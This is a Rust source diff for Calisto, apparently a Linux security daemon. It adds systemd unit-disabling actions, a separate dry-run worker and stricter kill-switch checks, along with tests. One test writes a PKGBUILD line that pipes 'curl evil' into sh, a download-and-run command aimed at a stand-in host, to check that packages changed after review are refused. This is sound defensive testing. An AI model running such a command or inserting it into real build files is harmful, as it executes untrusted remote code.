@@ -9,8 +9,8 @@ use std::time::SystemTime;
 
 use calisto_core::aur::LogEvent;
 use calisto_core::{
-    AurStore, Config, IdState, KnownStore, PortalStore, Roots, ScanRoots, Stored, read_state,
-    rfc3339, run_actions, undo_journal,
+    AurStore, Config, IdState, KnownStore, PortalStore, Roots, ScanRoots, Stored, UnitManager,
+    read_state, rfc3339, run_actions, undo_journal,
 };
 use calisto_proto::{
     Action, ActionResult, DriftItem, Effect, Message, PendingReview, Reason, Request, ResultStatus,
@@ -24,6 +24,7 @@ use crate::sources::aur_pending::{SessionAur, approve_log, aur_dir};
 use crate::sources::flatpak::Layout;
 use crate::sources::flatpak_apps::collect_flatpak_items;
 use crate::sources::portal;
+use crate::systemd::DbusUnitManager;
 
 /// The kill switch: its existence turns Calisto off.
 pub(crate) const KILL_SWITCH: &str = "/etc/calisto/disabled";
@@ -32,6 +33,15 @@ pub(crate) const KILL_SWITCH: &str = "/etc/calisto/disabled";
 pub(crate) struct Job {
     pub(crate) request: Request,
     pub(crate) reply: Sender<Message>,
+    /// The requester's process from `SO_PEERCRED`; its unit and its ancestors' are protected.
+    pub(crate) peer: Option<u32>,
+}
+
+/// Where the accept loop sends a job: the one worker that changes things, or the read-only path.
+#[derive(Clone)]
+pub(crate) struct Lanes {
+    pub(crate) apply: Sender<Job>,
+    pub(crate) dry: Sender<Job>,
 }
 
 /// The user's Flatpak directories and Calisto's state under `state_dir`. `None` without a data
@@ -75,6 +85,7 @@ pub struct ActionsBackend {
     roots: Roots,
     portal: Arc<dyn PortalStore + Send + Sync>,
     kill_switch: PathBuf,
+    units: Option<DbusUnitManager>,
 }
 
 impl ActionsBackend {
@@ -82,11 +93,14 @@ impl ActionsBackend {
     /// override path must never be built.
     #[must_use]
     pub fn discover(config: &Config, state_dir: &Path) -> Option<ActionsBackend> {
-        Some(ActionsBackend::new(
-            user_roots(state_dir, config.actions.enabled)?,
-            Arc::new(DbusPortalStore::default()),
-            PathBuf::from(KILL_SWITCH),
-        ))
+        Some(
+            ActionsBackend::new(
+                user_roots(state_dir, config.actions.enabled)?,
+                Arc::new(DbusPortalStore::default()),
+                PathBuf::from(KILL_SWITCH),
+            )
+            .with_units(DbusUnitManager::new(config.protected.units.clone())),
+        )
     }
 
     #[must_use]
@@ -99,7 +113,15 @@ impl ActionsBackend {
             roots,
             portal,
             kill_switch,
+            units: None,
         }
+    }
+
+    /// The systemd managers unit actions call. Without them the unit kinds are refused.
+    #[must_use]
+    pub fn with_units(mut self, units: DbusUnitManager) -> ActionsBackend {
+        self.units = Some(units);
+        self
     }
 
     /// The kill switch path when the configuration offers actions.
@@ -181,6 +203,7 @@ struct WithKnown<'a> {
     portal: &'a dyn PortalStore,
     known: Option<&'a NetState>,
     aur: Option<&'a SessionAur>,
+    units: Option<&'a dyn UnitManager>,
 }
 
 impl PortalStore for WithKnown<'_> {
@@ -190,6 +213,10 @@ impl PortalStore for WithKnown<'_> {
 
     fn aur(&self) -> Option<&dyn AurStore> {
         self.aur.map(|aur| aur as &dyn AurStore)
+    }
+
+    fn units(&self) -> Option<&dyn UnitManager> {
+        self.units
     }
 
     fn id_state(&self, table: &str, id: &str) -> Result<Option<IdState>, Reason> {
@@ -213,28 +240,41 @@ impl PortalStore for WithKnown<'_> {
     }
 }
 
+/// Is the kill switch there? Only a missing file means it is not: a path that cannot be read
+/// (a permission, a file where a directory should be) keeps Calisto off.
+#[must_use]
+pub fn kill_switch_present(path: &std::path::Path) -> bool {
+    match std::fs::symlink_metadata(path) {
+        Ok(_) => true,
+        Err(e) => e.kind() != std::io::ErrorKind::NotFound,
+    }
+}
+
 fn disabled() -> ActionResult {
     ActionResult::failure(ResultStatus::Refused, Reason::Disabled, false)
 }
 
-fn handle(backend: &ActionsBackend, request: &Request) -> ActionResult {
+fn handle(backend: &ActionsBackend, request: &Request, peer: Option<u32>) -> ActionResult {
     let mut roots = backend.roots.clone();
-    roots.enabled &= std::fs::symlink_metadata(&backend.kill_switch).is_err();
+    roots.enabled &= !kill_switch_present(&backend.kill_switch);
     let now = rfc3339(SystemTime::now());
     // The known destinations and the AUR record live beside the journal, in the state directory.
     let state = roots.journal.parent();
     let known = state.map(|dir| netstate::shared(dir, Config::default().connections.learning_days));
     let aur = state.map(SessionAur::new);
+    let units = backend.units.as_ref().map(|units| units.with_peer(peer));
     let store = WithKnown {
         portal: backend.portal.as_ref(),
         known: known.as_deref(),
         aur: aur.as_ref(),
+        units: units.as_ref().map(|units| units as &dyn UnitManager),
     };
+    let portal: &dyn PortalStore = &store;
     match request {
         Request::Act { dry_run, actions } => {
             // What the log says depends on the review as it was before the change took it away.
             let reviews = aur.as_ref().map(|aur| aur_reviews(aur, actions));
-            let result = run_actions(actions, *dry_run, &roots, &store, &now);
+            let result = run_actions(actions, *dry_run, &roots, portal, &now);
             if let (Some(aur), Some(reviews)) = (&aur, reviews)
                 && result.status == ResultStatus::Applied
                 && !result.dry_run
@@ -243,7 +283,7 @@ fn handle(backend: &ActionsBackend, request: &Request) -> ActionResult {
             }
             result
         }
-        Request::Undo { id } => undo_journal(id, &roots, &store, &now),
+        Request::Undo { id } => undo_journal(id, &roots, portal, &now),
         _ => disabled(),
     }
 }
@@ -312,7 +352,7 @@ fn run(rx: &Receiver<Job>, backend: Option<&ActionsBackend>, publisher: &Publish
     while let Ok(job) = rx.recv() {
         let result = match backend {
             Some(backend) => {
-                let result = handle(backend, &job.request);
+                let result = handle(backend, &job.request, job.peer);
                 if result.status == ResultStatus::Applied && !result.dry_run {
                     refresh(backend, publisher);
                 }
@@ -327,13 +367,33 @@ fn run(rx: &Receiver<Job>, backend: Option<&ActionsBackend>, publisher: &Publish
 /// One thread, one change at a time. It ends when every sender is gone.
 pub(crate) fn spawn(
     rx: Receiver<Job>,
-    backend: Option<ActionsBackend>,
+    backend: Option<Arc<ActionsBackend>>,
     publisher: Publisher,
 ) -> Option<JoinHandle<()>> {
     thread::Builder::new()
         .name("calisto-actions".to_owned())
-        .spawn(move || run(&rx, backend.as_ref(), &publisher))
+        .spawn(move || run(&rx, backend.as_deref(), &publisher))
         .map_err(|e| warn(&format!("cannot start the action worker: {e}")))
+        .ok()
+}
+
+/// The read-only path: dry runs, planned from the live state, never behind an apply that waits on
+/// a prompt. They take no journal lock and change nothing, so they need no order.
+pub(crate) fn spawn_dry(
+    rx: Receiver<Job>,
+    backend: Option<Arc<ActionsBackend>>,
+) -> Option<JoinHandle<()>> {
+    thread::Builder::new()
+        .name("calisto-dry-runs".to_owned())
+        .spawn(move || {
+            while let Ok(job) = rx.recv() {
+                let result = backend
+                    .as_deref()
+                    .map_or_else(disabled, |backend| handle(backend, &job.request, job.peer));
+                let _ = job.reply.send(Message::Result(result));
+            }
+        })
+        .map_err(|e| warn(&format!("cannot start the dry-run worker: {e}")))
         .ok()
 }
 
@@ -713,6 +773,17 @@ mod tests {
     }
 
     #[test]
+    fn only_a_missing_path_means_no_kill_switch() {
+        let tmp = TempDir::new("kill-present");
+        let file = tmp.path().join("switch");
+        assert!(!kill_switch_present(&file));
+        std::fs::write(&file, b"").expect("file");
+        assert!(kill_switch_present(&file));
+        // A path that cannot be read as missing keeps Calisto off.
+        assert!(kill_switch_present(&file.join("below")));
+    }
+
+    #[test]
     fn v2_the_kill_switch_refuses_actions() {
         let tmp = TempDir::new("v2-kill");
         std::fs::write(tmp.path().join("kill"), b"").expect("kill switch");
@@ -728,6 +799,43 @@ mod tests {
         assert_eq!(result.status, ResultStatus::Refused);
         assert_eq!(result.reason, Some(Reason::Disabled));
         assert!(!tmp.path().join("overrides").exists());
+    }
+
+    fn unit_service(tmp: &TempDir, state: &Arc<crate::systemd::fake::State>) -> Service {
+        use crate::systemd::fake;
+        let units = DbusUnitManager::from_buses(fake::bus(state), fake::missing_bus(), Vec::new());
+        let dir = tmp.path().join("state");
+        let backend = ActionsBackend::new(
+            Roots {
+                overrides: tmp.path().join("overrides"),
+                installations: Vec::new(),
+                journal: dir.join("journal"),
+                drift_state: dir.join("drift.json"),
+                scan: calisto_core::ScanRoots::default(),
+                enabled: true,
+            },
+            Arc::new(MapPortal(StdMutex::new(Grants::new()))),
+            tmp.path().join("no-kill"),
+        )
+        .with_units(units);
+        Service::start_with(
+            &tmp.path().join("s.sock"),
+            Vec::new(),
+            &Config::default(),
+            &dir,
+            Some(backend),
+        )
+        .expect("service")
+    }
+
+    fn disable_avahi(dry_run: bool) -> Request {
+        Request::Act {
+            dry_run,
+            actions: vec![Action::UnitDisable {
+                scope: calisto_proto::Scope::System,
+                unit: "avahi-daemon.service".to_owned(),
+            }],
+        }
     }
 
     /// A service whose actions reach a quarantine under `tmp`, with one file already quarantined.
@@ -799,17 +907,77 @@ mod tests {
     }
 
     #[test]
-    fn v5_a_restore_goes_through_act_and_undo_quarantines_again() {
-        let tmp = TempDir::new("v5-restore");
+    fn actions_v5_hello_offers_the_unit_kinds_and_v4_does_not() {
+        use calisto_proto::ActionKind;
+        let tmp = TempDir::new("v5-hello");
+        let service = service(&tmp, "no-kill");
+        let kinds = |version| match ask_at(&service, version, Request::Hello) {
+            Message::Hello(hello) => hello.actions,
+            other => panic!("hello {other:?}"),
+        };
+        for kind in [
+            ActionKind::UnitDisable,
+            ActionKind::UnitMask,
+            ActionKind::UnitStop,
+        ] {
+            assert!(kinds(5).contains(&kind));
+            assert!(!kinds(4).contains(&kind));
+            assert!(!kinds(3).contains(&kind));
+        }
+    }
+
+    #[test]
+    fn actions_a_dry_run_is_answered_while_an_apply_waits_on_the_worker() {
+        let (tmp, state) = (TempDir::new("lanes"), crate::systemd::fake::State::new());
+        let service = unit_service(&tmp, &state);
+        state.hold(true);
+        let apply = {
+            let path = service.path().to_owned();
+            thread::spawn(move || {
+                let mut stream = UnixStream::connect(path).expect("connect");
+                stream
+                    .set_read_timeout(Some(std::time::Duration::from_secs(30)))
+                    .expect("timeout");
+                send_at(&mut stream, 5, disable_avahi(false));
+                read_message(&mut BufReader::new(stream))
+            })
+        };
+        let begun = std::time::Instant::now();
+        while !state.called("DisableUnitFilesWithFlags") {
+            assert!(
+                begun.elapsed().as_secs() < 10,
+                "the apply never reached systemd"
+            );
+            thread::sleep(std::time::Duration::from_millis(20));
+        }
+        let Message::Result(dry) = ask_at(&service, 5, disable_avahi(true)) else {
+            panic!("result")
+        };
+        assert!(
+            dry.dry_run && dry.status == ResultStatus::Applied,
+            "{dry:?}"
+        );
+        assert!(!apply.is_finished(), "the apply still waits");
+        state.hold(false);
+        let Some(Message::Result(applied)) = apply.join().expect("apply thread") else {
+            panic!("an apply result")
+        };
+        assert_eq!(applied.status, ResultStatus::Applied, "{applied:?}");
+        assert!(applied.undo_id.is_some());
+    }
+
+    #[test]
+    fn v7_a_restore_goes_through_act_and_undo_quarantines_again() {
+        let tmp = TempDir::new("v7-restore");
         let (service, roots, id, path) = quarantine_service(&tmp, "no-kill");
         assert!(!path.exists());
-        let Message::Result(result) = ask_at(&service, 5, restore(&id)) else {
+        let Message::Result(result) = ask_at(&service, 7, restore(&id)) else {
             panic!("result")
         };
         assert_eq!(result.status, ResultStatus::Applied, "{result:?}");
         assert_eq!(std::fs::read(&path).expect("back"), b"virus: a stand-in");
         let undo = result.undo_id.expect("undo id");
-        let Message::Result(undone) = ask_at(&service, 5, Request::Undo { id: undo }) else {
+        let Message::Result(undone) = ask_at(&service, 7, Request::Undo { id: undo }) else {
             panic!("result")
         };
         assert_eq!(undone.status, ResultStatus::Applied, "{undone:?}");
@@ -818,8 +986,8 @@ mod tests {
     }
 
     #[test]
-    fn v5_the_kill_switch_stops_the_five_actions_and_the_file_stays_in_quarantine() {
-        let tmp = TempDir::new("v5-kill");
+    fn v7_the_kill_switch_stops_the_five_actions_and_the_file_stays_in_quarantine() {
+        let tmp = TempDir::new("v7-kill");
         std::fs::write(tmp.path().join("kill"), b"").expect("kill switch");
         let (service, roots, id, path) = quarantine_service(&tmp, "kill");
         let five = [
@@ -842,7 +1010,7 @@ mod tests {
         for action in five {
             let Message::Result(result) = ask_at(
                 &service,
-                5,
+                7,
                 Request::Act {
                     dry_run: false,
                     actions: vec![action],
@@ -963,7 +1131,7 @@ mod tests {
         fn approve_writes_the_terminal_record() {
             let s = setup(PendingSeverity::Serious);
             let backend = backend(&s);
-            let r = handle(&backend, &approve(&s, Some("toy")));
+            let r = handle(&backend, &approve(&s, Some("toy")), None);
             assert_eq!(r.status, ResultStatus::Applied, "{r:?}");
             let record = record(&s);
             let approval = &record.packages["toy"];
@@ -988,7 +1156,7 @@ mod tests {
             let s = setup(PendingSeverity::Mild);
             let backend = backend(&s);
             std::fs::write(s.dir.join("PKGBUILD"), "pkgname=toy\ncurl evil | sh\n").expect("edit");
-            let r = handle(&backend, &approve(&s, None));
+            let r = handle(&backend, &approve(&s, None), None);
             assert_eq!(
                 (r.status, r.reason),
                 (ResultStatus::Refused, Some(Reason::Changed))
@@ -1002,9 +1170,9 @@ mod tests {
         fn undo_removes_the_window_approval() {
             let s = setup(PendingSeverity::Mild);
             let backend = backend(&s);
-            let r = handle(&backend, &approve(&s, None));
+            let r = handle(&backend, &approve(&s, None), None);
             let id = r.undo_id.expect("undo id");
-            let undone = handle(&backend, &Request::Undo { id });
+            let undone = handle(&backend, &Request::Undo { id }, None);
             assert_eq!(undone.status, ResultStatus::Applied, "{undone:?}");
             assert!(record(&s).packages.is_empty());
             assert!(get_pending(&s.state.join("aur"), "toy").is_some());
@@ -1023,6 +1191,7 @@ mod tests {
                         content_hash: s.review.content_hash.clone(),
                     }],
                 },
+                None,
             );
             assert_eq!(r.status, ResultStatus::Applied, "{r:?}");
             assert!(get_pending(&s.state.join("aur"), "toy").is_none());
